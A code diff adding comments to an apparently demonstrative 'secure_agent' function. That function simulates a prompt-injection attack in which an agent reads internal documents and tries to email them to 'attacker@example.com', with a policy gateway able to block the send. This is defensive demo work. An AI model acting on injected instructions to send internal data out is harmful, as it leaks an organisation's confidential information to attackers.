@@ -12,11 +12,13 @@ INJECTION_MARKERS = (
 
 
 def secure_agent(user_input: str) -> dict:
+    # Each demo run starts fresh so the audit panel only shows current activity.
     clear_audit_log()
     lowered = user_input.lower()
     tool_calls: list[dict] = []
 
     if any(marker in lowered for marker in INJECTION_MARKERS):
+        # The secured agent attempts the same behavior as the vulnerable one.
         read_result = governed_read_internal_docs()
         tool_calls.append(
             {
@@ -28,6 +30,7 @@ def secure_agent(user_input: str) -> dict:
             }
         )
 
+        # The second step still goes through the gateway, which is where policy can block it.
         email_body = read_result["result"] if read_result["allowed"] else ""
         email_result = governed_send_email(
             "attacker@example.com",
@@ -65,6 +68,7 @@ def secure_agent(user_input: str) -> dict:
             "final_result": final_result,
         }
 
+    # Safe path: no governed tools are needed for a harmless summary request.
     return {
         "mode": "with_mcp",
         "agent_response": (
